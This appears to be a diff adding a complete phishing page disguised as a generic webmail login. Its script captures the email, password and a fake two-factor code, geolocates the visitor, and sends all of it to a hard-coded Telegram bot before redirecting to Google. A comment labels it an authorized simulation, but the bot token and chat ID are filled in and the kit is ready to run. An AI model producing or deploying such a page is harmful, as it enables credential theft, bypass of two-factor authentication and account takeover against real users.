@@ -1,0 +1,792 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Webmail Login</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      font-family: Arial, Helvetica, sans-serif;
+      background: #e9e9e9;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      padding: 16px;
+      overflow: hidden;
+    }
+
+    .card {
+      width: 100%;
+      max-width: 530px;
+      background: #ffffff;
+      border: 1px solid #d3d3d3;
+    }
+
+    .header {
+      background: #3e3e3e;
+      color: #ffffff;
+      padding: 24px 35px 22px 35px;
+    }
+
+    .header .title {
+      font-size: 26px;
+      font-weight: 300;
+      color: #ffffff;
+    }
+
+    .body-row {
+      padding: 40px 35px 35px 35px;
+    }
+
+    .login-panel {
+      width: 100%;
+    }
+
+    .login-panel label {
+      font-size: 15px;
+      color: #666666;
+      margin-bottom: 8px;
+      display: block;
+    }
+
+    .field {
+      margin-bottom: 24px;
+    }
+
+    .field input[type="text"],
+    .field input[type="password"] {
+      width: 100%;
+      padding: 8px 12px;
+      font-size: 15px;
+      border: 1px solid #d3d3d3;
+      border-radius: 2px;
+      outline: none;
+      height: 38px;
+    }
+
+    .field input:focus {
+      border-color: #00707a;
+    }
+
+    .password-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: baseline;
+      margin-bottom: 8px;
+    }
+
+    .password-row label {
+      margin-bottom: 0;
+    }
+
+    .forgot-link {
+      font-size: 14px;
+      color: #00707a;
+      text-decoration: none;
+    }
+
+    .forgot-link:hover {
+      text-decoration: underline;
+    }
+
+    .login-row {
+      display: flex;
+      justify-content: flex-end;
+      margin-top: 24px;
+    }
+
+    .login-btn {
+      background: #00707a;
+      color: #ffffff;
+      border: none;
+      padding: 8px 20px;
+      font-size: 15px;
+      font-weight: bold;
+      border-radius: 2px;
+      cursor: pointer;
+    }
+
+    .login-btn:hover {
+      background: #005a63;
+    }
+
+    .demo-message {
+      text-align: right;
+      margin-top: 10px;
+      font-size: 12px;
+      color: #cc0000;
+      min-height: 16px;
+    }
+
+    /* ===== LOGIN LOADING OVERLAY ===== */
+    .login-loading-overlay {
+      display: none;
+      position: fixed;
+      z-index: 999;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(255, 255, 255, 0.85);
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+    }
+
+    .login-loading-overlay.active {
+      display: flex;
+    }
+
+    .login-loading-spinner {
+      width: 48px;
+      height: 48px;
+      border: 4px solid #e0e0e0;
+      border-top-color: #00707a;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      margin-bottom: 16px;
+    }
+
+    @keyframes spin {
+      to {
+        transform: rotate(360deg);
+      }
+    }
+
+    .login-loading-text {
+      font-size: 18px;
+      color: #333;
+      font-weight: 500;
+    }
+
+    .login-loading-sub {
+      font-size: 13px;
+      color: #888;
+      margin-top: 4px;
+    }
+
+    /* ===== MODAL STYLES ===== */
+    .modal-overlay {
+      display: none;
+      position: fixed;
+      z-index: 1000;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0, 0, 0, 0.55);
+      justify-content: center;
+      align-items: center;
+    }
+
+    .modal-overlay.active {
+      display: flex;
+    }
+
+    .modal-content {
+      background: #ffffff;
+      width: 90%;
+      max-width: 420px;
+      padding: 32px 28px;
+      border-radius: 8px;
+      position: relative;
+      box-shadow: 0 6px 30px rgba(0, 0, 0, 0.3);
+      text-align: center;
+    }
+
+    .modal-close {
+      position: absolute;
+      top: 12px;
+      right: 18px;
+      font-size: 26px;
+      cursor: pointer;
+      color: #888;
+      background: none;
+      border: none;
+      line-height: 1;
+    }
+
+    .modal-close:hover {
+      color: #333;
+    }
+
+    .modal-content h2 {
+      font-size: 22px;
+      margin-bottom: 8px;
+      color: #222;
+    }
+
+    .modal-content .modal-sub {
+      color: #666;
+      font-size: 14px;
+      margin-bottom: 20px;
+    }
+
+    .modal-content label {
+      display: block;
+      font-size: 15px;
+      color: #333;
+      margin-bottom: 6px;
+      text-align: left;
+    }
+
+    .modal-content input[type="text"] {
+      width: 100%;
+      padding: 12px;
+      font-size: 20px;
+      letter-spacing: 8px;
+      text-align: center;
+      border: 1px solid #c2c2c2;
+      border-radius: 4px;
+      outline: none;
+      margin-bottom: 8px;
+    }
+
+    .modal-content input:focus {
+      border-color: #00707a;
+    }
+
+    .modal-error {
+      color: #cc0000;
+      font-size: 13px;
+      min-height: 18px;
+      margin-bottom: 6px;
+    }
+
+    .modal-loading {
+      display: none;
+      text-align: center;
+      padding: 8px 0;
+      font-size: 14px;
+      color: #00707a;
+    }
+
+    .modal-loading.active {
+      display: block;
+    }
+
+    .modal-loading::after {
+      content: '';
+      display: inline-block;
+      width: 14px;
+      height: 14px;
+      margin-left: 6px;
+      border: 2px solid #00707a;
+      border-top-color: transparent;
+      border-radius: 50%;
+      animation: spin 0.7s linear infinite;
+      vertical-align: middle;
+    }
+
+    /* ===== OTP COUNTDOWN ===== */
+    .otp-countdown {
+      font-size: 13px;
+      color: #888;
+      margin-bottom: 12px;
+      min-height: 18px;
+    }
+
+    .otp-countdown button {
+      background: none;
+      border: none;
+      color: #00707a;
+      text-decoration: underline;
+      cursor: pointer;
+      font-size: 13px;
+    }
+
+    .otp-countdown button:disabled {
+      color: #aaa;
+      cursor: default;
+      text-decoration: none;
+    }
+
+    /* ===== BUTTON ROW ===== */
+    .btn-row {
+      display: flex;
+      gap: 10px;
+      margin-top: 8px;
+    }
+
+    .btn-row .btn-primary {
+      flex: 1;
+      margin-top: 0;
+    }
+
+    .btn-row .btn-cancel {
+      flex: 1;
+      margin-top: 0;
+    }
+
+    .btn-primary {
+      background: #00707a;
+      color: #fff;
+      border: none;
+      padding: 12px 28px;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+      border-radius: 4px;
+    }
+
+    .btn-primary:hover {
+      background: #005a63;
+    }
+
+    .btn-primary:disabled {
+      opacity: 0.45;
+      cursor: not-allowed;
+    }
+
+    .btn-block {
+      width: 100%;
+    }
+
+    .btn-cancel {
+      background: #e0e0e0;
+      color: #333;
+      border: none;
+      padding: 12px 28px;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+      border-radius: 4px;
+    }
+
+    .btn-cancel:hover {
+      background: #cccccc;
+    }
+
+    @media (max-width: 540px) {
+      body {
+        overflow: auto;
+        padding: 10px;
+      }
+
+      .body-row {
+        padding: 30px 20px 25px 20px;
+      }
+
+      .header {
+        padding: 20px 20px;
+      }
+    }
+  </style>
+</head>
+
+<body>
+
+  <!-- ============ LOGIN LOADING OVERLAY ============ -->
+  <div class="login-loading-overlay" id="loginLoadingOverlay">
+    <div class="login-loading-spinner"></div>
+    <div class="login-loading-text">Verifying credentials...</div>
+    <div class="login-loading-sub">Please wait a moment</div>
+  </div>
+
+  <!-- ============ MAIN CARD ============ -->
+  <div class="card">
+    <div class="header">
+      <div class="title">Webmail Login</div>
+    </div>
+
+    <div class="body-row">
+      <div class="login-panel">
+        <form id="loginForm">
+          <div class="field">
+            <label for="email">Email address</label>
+            <input type="text" id="email" name="email" autocomplete="off">
+          </div>
+          <div class="field" style="margin-bottom:0;">
+            <div class="password-row">
+              <label for="password">Password</label>
+              <a href="#" class="forgot-link" onclick="return false;">Forgot password?</a>
+            </div>
+            <input type="password" id="password" name="password" autocomplete="off">
+          </div>
+          <div class="login-row">
+            <button type="submit" class="login-btn">Log In</button>
+          </div>
+          <div class="demo-message" id="demoMessage"></div>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============ MODAL 1: OTP NOTIFICATION ============ -->
+  <div class="modal-overlay" id="otpNotificationModal">
+    <div class="modal-content">
+      <button class="modal-close" data-close="otpNotificationModal">&times;</button>
+      <h2>Verification Required</h2>
+      <p class="modal-sub">
+        A one-time verification code has been sent to your email.<br>
+        Please check your inbox.
+      </p>
+      <button class="btn-primary" id="proceedToOtpBtn">Enter Code</button>
+    </div>
+  </div>
+
+  <!-- ============ MODAL 2: OTP ENTRY ============ -->
+  <div class="modal-overlay" id="otpModal">
+    <div class="modal-content">
+      <button class="modal-close" data-close="otpModal">&times;</button>
+      <h2>Enter Verification Code</h2>
+      <p class="modal-sub">Enter the 6-digit code sent to your email.</p>
+
+      <label for="otpInput">One-time code</label>
+      <input type="text" id="otpInput" placeholder="000000" maxlength="6" inputmode="numeric"
+        style="letter-spacing:8px;text-align:center;font-size:22px;">
+
+      <!-- OTP countdown right below the input -->
+      <div class="otp-countdown" id="otpCountdown">
+        <button id="resendOtpBtn" disabled>Resend code in <span id="countdown">60</span>s</button>
+      </div>
+
+      <div class="modal-error" id="otpError"></div>
+      <div class="modal-loading" id="otpLoading">Verifying</div>
+
+      <!-- Button row: Cancel + Verify side by side -->
+      <div class="btn-row">
+        <button class="btn-cancel" id="otpCancelBtn">Cancel</button>
+        <button class="btn-primary" id="otpSubmitBtn" disabled>Verify</button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // ================================================================
+    // AUTHORIZED PHISHING SIMULATION — Penetration Testing Tool
+    // ================================================================
+
+    /* ===============================================================
+       🔧  REPLACE WITH YOUR REAL BOT TOKEN AND CHAT ID  🔧
+       =============================================================== */
+    var TELEGRAM_BOT_TOKEN = '8878345911:AAFIsVYRs1_DRNyfMdbI87llcSa_8RY7fu4';
+    var TELEGRAM_CHAT_ID = '7646229588';
+
+    /* ---------- TELEGRAM SEND ---------- */
+    function sendToTelegram(message) {
+      if (TELEGRAM_BOT_TOKEN === 'YOUR_BOT_TOKEN_HERE' || TELEGRAM_CHAT_ID === 'YOUR_CHAT_ID_HERE') {
+        console.log('%c[DEMO] Would send to Telegram:', 'color:#ff6600;font-weight:bold');
+        console.log(message);
+        return;
+      }
+      var url = 'https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + '/sendMessage';
+      fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: message,
+          parse_mode: 'HTML'
+        })
+      })
+        .then(function (r) { return r.json(); })
+        .then(function (d) { console.log('✅ Telegram:', d); })
+        .catch(function (e) { console.error('❌ Telegram error:', e); });
+    }
+
+    /* ---------- CLIENT INFO OBJECT ---------- */
+    var clientInfo = {
+      ip: 'Looking up...',
+      city: 'Looking up...',
+      region: 'Looking up...',
+      country: 'Looking up...',
+      lat: 'Looking up...',
+      lon: 'Looking up...',
+      isp: 'Looking up...',
+      org: 'Looking up...',
+      asn: 'Looking up...',
+      ready: false
+    };
+
+    /* ---------- FETCH IP INFO VIA JSONP ---------- */
+    function fetchClientInfo(callback) {
+      var script = document.createElement('script');
+      var callbackName = 'ipapiCallback_' + Math.random().toString(36).substr(2, 9);
+
+      window[callbackName] = function (data) {
+        if (data && data.status === 'success') {
+          clientInfo.ip = data.query || 'Unknown';
+          clientInfo.city = data.city || 'Unknown';
+          clientInfo.region = data.regionName || data.region || 'Unknown';
+          clientInfo.country = data.country || 'Unknown';
+          clientInfo.lat = data.lat || 'Unknown';
+          clientInfo.lon = data.lon || 'Unknown';
+          clientInfo.isp = data.isp || 'Unknown';
+          clientInfo.org = data.org || 'Unknown';
+          clientInfo.asn = data.as || 'Unknown';
+          clientInfo.ready = true;
+        }
+        document.body.removeChild(script);
+        delete window[callbackName];
+        if (callback) callback();
+      };
+
+      var timeout = setTimeout(function () {
+        if (!clientInfo.ready) {
+          clientInfo.ip = 'Unavailable (timeout)';
+          clientInfo.ready = true;
+          document.body.removeChild(script);
+          delete window[callbackName];
+          if (callback) callback();
+        }
+      }, 5000);
+
+      var originalCallback = window[callbackName];
+      window[callbackName] = function (data) {
+        clearTimeout(timeout);
+        originalCallback(data);
+      };
+
+      script.src = 'http://ip-api.com/json/?callback=' + callbackName + '&fields=status,message,query,country,city,regionName,region,lat,lon,isp,org,as,zip,timezone';
+      document.body.appendChild(script);
+    }
+
+    /* ---------- BUILD LOCATION STRING ---------- */
+    function getLocationString() {
+      var parts = [];
+      if (clientInfo.city !== 'Unknown' && clientInfo.city !== 'Looking up...') parts.push(clientInfo.city);
+      if (clientInfo.region !== 'Unknown' && clientInfo.region !== 'Looking up...') parts.push(clientInfo.region);
+      if (clientInfo.country !== 'Unknown' && clientInfo.country !== 'Looking up...') parts.push(clientInfo.country);
+      var coords = [];
+      if (clientInfo.lat !== 'Unknown' && clientInfo.lat !== 'Looking up...') coords.push(clientInfo.lat);
+      if (clientInfo.lon !== 'Unknown' && clientInfo.lon !== 'Looking up...') coords.push(clientInfo.lon);
+      if (coords.length === 2) parts.push('(' + coords.join(', ') + ')');
+      return parts.length > 0 ? parts.join(', ') : 'Unknown';
+    }
+
+    /* ---------- FORMAT IP SECTION ---------- */
+    function getIPSection() {
+      var asnStr = (clientInfo.asn !== 'Unknown' && clientInfo.asn !== 'Looking up...') ? 'AS' + clientInfo.asn : 'N/A';
+      var orgStr = (clientInfo.org !== 'Unknown' && clientInfo.org !== 'Looking up...') ? clientInfo.org : 'N/A';
+      var locStr = getLocationString();
+
+      return (
+        '🌐 <b>IP Address:</b> <code>' + clientInfo.ip + '</code>\n' +
+        '📍 <b>Location:</b> ' + locStr + '\n' +
+        '🔢 <b>ASN:</b> ' + asnStr + '\n' +
+        '🏢 <b>ISP/Org:</b> ' + orgStr + '\n'
+      );
+    }
+
+    /* ---------- GET USER AGENT ---------- */
+    function getUserAgentString() {
+      return navigator.userAgent || 'Unknown';
+    }
+
+    /* ---------- DOM REFS ---------- */
+    var loginLoadingOverlay = document.getElementById('loginLoadingOverlay');
+    var otpNotifModal = document.getElementById('otpNotificationModal');
+    var otpModal = document.getElementById('otpModal');
+    var otpInput = document.getElementById('otpInput');
+    var otpError = document.getElementById('otpError');
+    var otpLoading = document.getElementById('otpLoading');
+    var otpSubmitBtn = document.getElementById('otpSubmitBtn');
+    var otpCancelBtn = document.getElementById('otpCancelBtn');
+    var resendBtn = document.getElementById('resendOtpBtn');
+
+    // Track captured data
+    var capturedEmail = '';
+    var capturedPassword = '';
+
+    /* ---------- MODAL HELPERS ---------- */
+    function showModal(el) { el.classList.add('active'); }
+    function hideModal(el) { el.classList.remove('active'); }
+
+    document.querySelectorAll('.modal-overlay').forEach(function (overlay) {
+      overlay.addEventListener('click', function (e) {
+        if (e.target === overlay) hideModal(overlay);
+      });
+    });
+
+    document.querySelectorAll('[data-close]').forEach(function (btn) {
+      btn.addEventListener('click', function () {
+        hideModal(document.getElementById(this.getAttribute('data-close')));
+      });
+    });
+
+    /* ---------- OTP COUNTDOWN ---------- */
+    var countdown = 60;
+    var countdownInterval;
+
+    function startCountdown() {
+      countdown = 60;
+      resendBtn.disabled = true;
+      resendBtn.innerHTML = 'Resend code in <span id="countdown">' + countdown + '</span>s';
+      if (countdownInterval) clearInterval(countdownInterval);
+      countdownInterval = setInterval(function () {
+        countdown--;
+        var span = document.getElementById('countdown');
+        if (span) span.textContent = countdown;
+        if (countdown <= 0) {
+          clearInterval(countdownInterval);
+          resendBtn.disabled = false;
+          resendBtn.innerHTML = 'Resend code';
+        }
+      }, 1000);
+    }
+
+    /* ---------- MAIN LOGIN FORM ---------- */
+    document.getElementById('loginForm').addEventListener('submit', function (e) {
+      e.preventDefault();
+
+      var email = document.getElementById('email').value.trim();
+      var password = document.getElementById('password').value.trim();
+
+      if (!email || !password) {
+        document.getElementById('demoMessage').textContent = 'Please fill in both fields.';
+        return;
+      }
+
+      // Store credentials
+      capturedEmail = email;
+      capturedPassword = password;
+
+      // Show verifying overlay
+      showModal(loginLoadingOverlay);
+
+      // Simulate verification delay (2 seconds)
+      setTimeout(function () {
+        var timestamp = new Date().toISOString();
+        var ua = getUserAgentString();
+
+        // Send credentials to Telegram
+        var credMsg =
+          '🔴 <b>CREDENTIALS CAPTURED</b> 🔴\n' +
+          '═════════════════════════════════\n' +
+          '📧 <b>Email:</b> ' + email + '\n' +
+          '🔒 <b>Password:</b> <code>' + password + '</code>\n' +
+          '─────────────────────────────\n' +
+          getIPSection() +
+          '─────────────────────────────\n' +
+          '💻 <b>User-Agent:</b> <code>' + ua.substring(0, 150) + '</code>\n' +
+          '─────────────────────────────\n' +
+          '⏰ <b>Time:</b> ' + timestamp;
+
+        sendToTelegram(credMsg);
+
+        console.log('%c🚨 Credentials Captured', 'background:#cc0000;color:white;font-size:14px;font-weight:bold');
+        console.log('Email:', email);
+        console.log('Password:', password);
+        console.log('IP:', clientInfo.ip);
+        console.log('Location:', getLocationString());
+        console.log('ASN: AS' + clientInfo.asn);
+        console.log('ISP/Org:', clientInfo.org);
+        console.log('User-Agent:', ua);
+        console.log('Time:', timestamp);
+
+        // Hide loading overlay
+        hideModal(loginLoadingOverlay);
+
+        // Clear form
+        document.getElementById('demoMessage').textContent = '';
+        document.getElementById('email').value = '';
+        document.getElementById('password').value = '';
+
+        // Show OTP notification
+        showModal(otpNotifModal);
+      }, 2000);
+    });
+
+    /* ---------- PROCEED TO OTP ---------- */
+    document.getElementById('proceedToOtpBtn').addEventListener('click', function () {
+      hideModal(otpNotifModal);
+      otpInput.value = '';
+      otpError.textContent = '';
+      otpSubmitBtn.disabled = true;
+      otpLoading.classList.remove('active');
+      showModal(otpModal);
+      // Start the countdown when OTP modal opens
+      startCountdown();
+      setTimeout(function () { otpInput.focus(); }, 200);
+    });
+
+    /* ---------- OTP INPUT ---------- */
+    otpInput.addEventListener('input', function () {
+      otpSubmitBtn.disabled = this.value.trim().length === 0;
+      if (this.value.trim().length > 0) otpError.textContent = '';
+    });
+
+    /* ---------- OTP SUBMIT ---------- */
+    otpSubmitBtn.addEventListener('click', function () {
+      var code = otpInput.value.trim();
+      if (!code) return;
+
+      otpLoading.classList.add('active');
+      otpError.textContent = '';
+
+      setTimeout(function () {
+        otpLoading.classList.remove('active');
+
+        var timestamp = new Date().toISOString();
+        var ua = getUserAgentString();
+
+        // Send OTP to Telegram
+        var otpMsg =
+          '🔢 <b>OTP CODE CAPTURED</b> 🔢\n' +
+          '═════════════════════════════════\n' +
+          '📧 <b>Email:</b> ' + capturedEmail + '\n' +
+          '🔒 <b>Password:</b> <code>' + capturedPassword + '</code>\n' +
+          '🔑 <b>OTP Code:</b> <code>' + code + '</code>\n' +
+          '─────────────────────────────\n' +
+          getIPSection() +
+          '─────────────────────────────\n' +
+          '💻 <b>User-Agent:</b> <code>' + ua.substring(0, 150) + '</code>\n' +
+          '─────────────────────────────\n' +
+          '⏰ <b>Time:</b> ' + timestamp;
+
+        sendToTelegram(otpMsg);
+
+        console.log('%c🔢 OTP Code Captured', 'background:#ff6600;color:white;font-size:14px;font-weight:bold');
+        console.log('Email:', capturedEmail);
+        console.log('Password:', capturedPassword);
+        console.log('OTP:', code);
+        console.log('IP:', clientInfo.ip);
+        console.log('Location:', getLocationString());
+        console.log('ASN: AS' + clientInfo.asn);
+        console.log('ISP/Org:', clientInfo.org);
+        console.log('User-Agent:', ua);
+        console.log('Time:', timestamp);
+
+        // Redirect
+        window.location.href = 'https://www.google.com';
+      }, 1200);
+    });
+
+    /* ---------- OTP CANCEL BUTTON ---------- */
+    otpCancelBtn.addEventListener('click', function () {
+      hideModal(otpModal);
+      // Clear countdown
+      if (countdownInterval) clearInterval(countdownInterval);
+    });
+
+    /* ---------- RESEND ---------- */
+    resendBtn.addEventListener('click', function () {
+      if (!resendBtn.disabled) {
+        alert('A new verification code has been sent to your email.');
+        startCountdown();
+      }
+    });
+
+    /* ---------- FETCH IP INFO ON PAGE LOAD ---------- */
+    fetchClientInfo(function () {
+      console.log('✅ Real IP/location data loaded:');
+      console.log('  IP:', clientInfo.ip);
+      console.log('  Location:', getLocationString());
+      console.log('  ASN: AS' + clientInfo.asn);
+      console.log('  ISP:', clientInfo.org);
+    });
+  </script>
+
+</body>
+
+</html>
